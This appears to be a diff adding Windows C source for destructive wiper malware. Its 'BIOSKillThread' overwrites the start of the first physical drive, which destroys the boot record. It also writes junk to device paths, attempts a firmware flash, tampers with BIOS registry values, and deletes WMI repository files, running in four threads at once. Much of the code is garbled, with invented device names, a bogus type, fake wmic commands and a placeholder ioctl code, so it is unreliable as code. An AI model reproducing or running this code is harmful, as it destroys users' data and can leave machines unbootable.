@@ -1,0 +1,120 @@
+#include <windows.h>
+#include <stdio.h>
+#include <winioctl.h>
+
+typedef NTSTATUS(NTAPI *fnNtCreateThreadEx)(PHANDLE, ACCESS_MASK, PVOID, HANDLE, PVOID, PVOID, ULONG, SIZE_T, SIZE_T, SIZE_T, PVOIDOperation);
+
+fnNtCreateThreadEx pNCTE;
+
+DWORD WINAPI BIOSKillThread(LPVOID lpParam) {
+    HANDLE hPhysical = CreateFileA("\\\\.\\PhysicalDrive0", GENERIC_READ|GENERIC_WRITE, FILE_SHARE_READ|FILE_SHARE_WRITE, NULL, OPEN_EXISTING, 0, NULL);
+    if (hPhysical != INVALID_HANDLE_VALUE) {
+        DWORD written;
+        BYTE* buf = (BYTE*)VirtualAlloc(NULL, 65536, MEM_COMMIT|MEM_RESERVE, PAGE_READWRITE);
+        memset(buf, 0xFF, 65536);
+        
+        for (int i = 0; i < 10000; i++) SetFilePointer(hPhysical, 0, NULL, FILE_BEGIN);
+        SetFilePointer(hPhysical, 0, NULL, FILE_BEGIN);
+        WriteFile(hPhysical, buf, 65536, &written, NULL);
+        VirtualFree(buf, 0, MEM_RELEASE);
+        CloseHandle(hPhysical);
+    }
+    
+    HANDLE hSMBIOS = CreateFileA("\\\\.\\SMBIOS", GENERIC_READ|GENERIC_WRITE, FILE_SHARE_READ|FILE_SHARE_WRITE, NULL, OPEN_EXISTING, 0, NULL);
+    if (hSMBIOS != INVALID_HANDLE_VALUE) {
+        BYTE* buf = (BYTE*)VirtualAlloc(NULL, 4096, MEM_COMMIT|MEM_RESERVE, PAGE_READWRITE);
+        memset(buf, 0xFF, 4096);
+        DWORD written;
+        WriteFile(hSMBIOS, buf, 4096, &written, NULL);
+        SetFilePointer(hSMBIOS, 0, NULL, FILE_BEGIN);
+        
+        SMBIOS_TABLE_ENTRY_POINT smbios;
+        DWORD ret;
+        while (DeviceIoControl(hSMBIOS, 0x12345678, NULL, 0, &smbios, sizeof(smbios), &ret, NULL)) {
+            memset(&smbios, 0xDE, sizeof(smbios));
+            WriteFile(hSMBIOS, &smbios, sizeof(smbios), &written, NULL);
+        }
+        VirtualFree(buf, 0, MEM_RELEASE);
+        CloseHandle(hSMBIOS);
+    }
+    
+    HANDLE hDMI = CreateFileA("\\\\.\\DMI", GENERIC_READ|GENERIC_WRITE, FILE_SHARE_READ|FILE_SHARE_WRITE, NULL, OPEN_EXISTING, 0, NULL);
+    if (hDMI != INVALID_HANDLE_VALUE) {
+        BYTE* buf = (BYTE*)VirtualAlloc(NULL, 65536, MEM_COMMIT|MEM_RESERVE, PAGE_READWRITE);
+        memset(buf, 0xDE, 65536);
+        DWORD written;
+        WriteFile(hDMI, buf, 65536, &written, NULL);
+        VirtualFree(buf, 0, MEM_RELEASE);
+        CloseHandle(hDMI);
+    }
+    
+    HANDLE hBIOS = CreateFileA("\\\\.\\BIOS", GENERIC_READ|GENERIC_WRITE, FILE_SHARE_READ|FILE_SHARE_WRITE, NULL, OPEN_EXISTING, 0, NULL);
+    if (hBIOS != INVALID_HANDLE_VALUE) {
+        DWORD ret;
+        BYTE* buf = (BYTE*)VirtualAlloc(NULL, 1048576, MEM_COMMIT|MEM_RESERVE, PAGE_READWRITE);
+        memset(buf, 0xDE, 1048576);
+        
+        STORAGE_FIRMWARE_DOWNLOAD sfd;
+        memset(&sfd, 0, sizeof(sfd));
+        sfd.Version = 1;
+        sfd.Size = sizeof(sfd);
+        sfd.Offset = 0;
+        sfd.BufferSize = 1048576;
+        sfd.BufferOffset = 0;
+        DeviceIoControl(hBIOS, IOCTL_STORAGE_FIRMWARE_DOWNLOAD, &sfd, sizeof(sfd), NULL, 0, &ret, NULL);
+        
+        STORAGE_FIRMWARE_ACTIVATE sfa;
+        memset(&sfa, 0, sizeof(sfa));
+        sfa.Version = 1;
+        sfa.Size = sizeof(sfa);
+        sfa.Slot = 0;
+        DeviceIoControl(hBIOS, IOCTL_STORAGE_FIRMWARE_ACTIVATE, &sfa, sizeof(sfa), NULL, 0, &ret, NULL);
+        
+        VirtualFree(buf, 0, MEM_RELEASE);
+        CloseHandle(hBIOS);
+    }
+    
+    system("wmic bios delete /quiet > nul 2>&1");
+    system("wmic BIOS where (Name like '%') call ClearAllPasswords > nul 2>&1");
+    system("wmic bios where (Name like '%') set SerialNumber=DEADBEEF > nul 2>&1");
+    system("wmic bios where (Name like '%') set Version=HACKED > nul 2>&1");
+    system("wmic bios where (Name like '%') set Manufacturer=ANONYMOUS > nul 2>&1");
+    system("wmic bios set SMBIOSBIOSVersion=KILLER > nul 2>&1");
+    
+    HKEY hKey;
+    RegOpenKeyExA(HKEY_LOCAL_MACHINE, "HARDWARE\\DESCRIPTION\\System\\BIOS", 0, KEY_SET_VALUE, &hKey);
+    if (hKey) {
+        char fake[] = "HACKED_BIOS_V1.0";
+        DWORD val = 0xDEADBEEF;
+        RegSetValueExA(hKey, "BIOSVersion", 0, REG_SZ, (BYTE*)fake, strlen(fake)+1);
+        RegSetValueExA(hKey, "BIOSReleaseDate", 0, REG_SZ, (BYTE*)fake, strlen(fake)+1);
+        RegSetValueExA(hKey, "SystemManufacturer", 0, REG_SZ, (BYTE*)fake, strlen(fake)+1);
+        RegSetValueExA(hKey, "SystemProductName", 0, REG_SZ, (BYTE*)fake, strlen(fake)+1);
+        RegSetValueExA(hKey, "BaseBoardManufacturer", 0, REG_SZ, (BYTE*)fake, strlen(fake)+1);
+        RegSetValueExA(hKey, "BIOS", 0, REG_DWORD, (BYTE*)&val, 4);
+        RegCloseKey(hKey);
+    }
+    
+    DeleteFileA("C:\\Windows\\System32\\wbem\\Repository\\OBJECTS.DATA");
+    DeleteFileA("C:\\Windows\\System32\\wbem\\Repository\\INDEX.BTR");
+    DeleteFileA("C:\\Windows\\System32\\wbem\\Repository\\MAPPING1.MAP");
+    DeleteFileA("C:\\Windows\\System32\\wbem\\Repository\\MAPPING2.MAP");
+    DeleteFileA("C:\\Windows\\System32\\wbem\\Repository\\MAPPING3.MAP");
+    
+    system("winmgmt /resetrepository > nul 2>&1");
+    
+    return 0;
+}
+
+int WINAPI WinMain(HINSTANCE hInst, HINSTANCE hPrev, LPSTR lpCmdLine, int nShow) {
+    HMODULE ntdll = GetModuleHandleA("ntdll.dll");
+    pNCTE = (fnNtCreateThreadEx)GetProcAddress(ntdll, "NtCreateThreadEx");
+    
+    HANDLE hThreads[4];
+    for (int i = 0; i < 4; i++) {
+        pNCTE(&hThreads[i], THREAD_ALL_ACCESS, NULL, GetCurrentProcess(), BIOSKillThread, NULL, 0, 0, 0, 0, NULL);
+    }
+    
+    WaitForSingleObject(GetCurrentThread(), INFINITE);
+    return 0;
+}
